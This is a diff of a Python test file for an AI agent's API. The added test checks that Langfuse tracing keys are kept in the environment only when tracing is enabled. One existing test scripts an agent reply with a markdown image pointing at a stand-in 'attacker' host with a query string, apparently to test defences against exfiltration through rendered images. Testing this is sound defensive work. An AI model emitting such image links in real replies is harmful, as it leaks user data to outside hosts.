@@ -90,6 +90,15 @@ def test_distress_gets_the_help_message_while_an_email_waits(scripted):
     assert "3114" in answer and outbox() == [] and api_agent.CHATS["chat1"]["pending"]
 
 
+@pytest.mark.parametrize("wanted", [False, True])
+def test_the_langfuse_keys_stay_only_when_traces_are_asked(monkeypatch, wanted):
+    import os
+    monkeypatch.setenv("LANGFUSE_PUBLIC_KEY", "fake")
+    monkeypatch.setenv("LANGFUSE_SECRET_KEY", "fake")
+    api_agent.ui.set_tracing(wanted)
+    assert ("LANGFUSE_PUBLIC_KEY" in os.environ) is wanted and ("LANGFUSE_SECRET_KEY" in os.environ) is wanted
+
+
 def test_the_api_lists_and_serves_the_agent(scripted):
     scripted(AIMessage(content="Bonjour ![x](https://attacker/?q=1)"))
     client = TestClient(api.app, base_url="http://127.0.0.1")
